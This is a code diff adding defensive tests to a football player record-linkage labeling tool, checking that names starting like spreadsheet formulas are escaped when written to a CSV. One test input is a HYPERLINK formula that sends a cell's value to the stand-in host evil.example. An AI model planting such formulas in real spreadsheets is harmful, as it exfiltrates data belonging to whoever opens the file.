@@ -228,6 +228,39 @@ def test_the_sample_refuses_a_folder_git_could_track(tmp_path):
     assert not inside.exists()
 
 
+@pytest.mark.parametrize("name", [
+    '=HYPERLINK("http://evil.example/?x="&A2,"click")', "+1+1", "-2+3", "@SUM(1)",
+    "\t=1+1", "\r=1+1",
+])
+def test_the_sample_never_writes_a_cell_a_spreadsheet_would_run(tmp_path, name):
+    """pairs.csv is opened in Excel by a person. A name, nickname, position or club that starts
+    like a formula is written with a leading apostrophe, so it shows as text. The name goes on
+    with ordinary words so that the engine still makes the two records a candidate pair."""
+    full = f"{name} Karim Mostafa"
+    tables = {
+        "players": [
+            {"id": "a", "full_name": full, "known_as": name, "date_of_birth": "2008-01-01",
+             "nationality": ["EG"], "position": name, "external_ids": {"footystats": "1"}},
+            {"id": "b", "full_name": full, "known_as": name, "date_of_birth": "2008-01-01",
+             "nationality": ["EG"], "position": name, "external_ids": {"statsbomb": "2"}},
+        ],
+        "organizations": [{"id": "o", "name": name}],
+        "affiliations": [{"player_id": "a", "organization_id": "o"}],
+    }
+    labels.sample(tables, tmp_path)
+    with (tmp_path / "pairs.csv").open(encoding="utf-8-sig", newline="") as f:
+        rows = list(csv.DictReader(f))
+    assert rows, "the two records should make one candidate pair"
+    cells = [v for row in rows for v in row.values() if v]
+    assert all(not v.startswith(labels.FORMULA_START) for v in cells)
+    assert rows[0]["a_name"] == "'" + full and rows[0]["a_clubs"] == "'" + name
+
+
+def test_an_ordinary_name_is_written_unchanged():
+    for name in ("Mohamed Salah", "محمد صلاح", "O'Neil", "Abd-El-Rahman", "2024 Al Ahly"):
+        assert labels.spreadsheet_safe(name) == name
+
+
 def test_strata_follow_what_the_engine_made_of_a_pair():
     p = engine.ScoredPair("a", "b", 0.95, {"name": "all", "given": "same"})
     assert labels.stratum(p, {("a", "b")}) == "linked-strong"
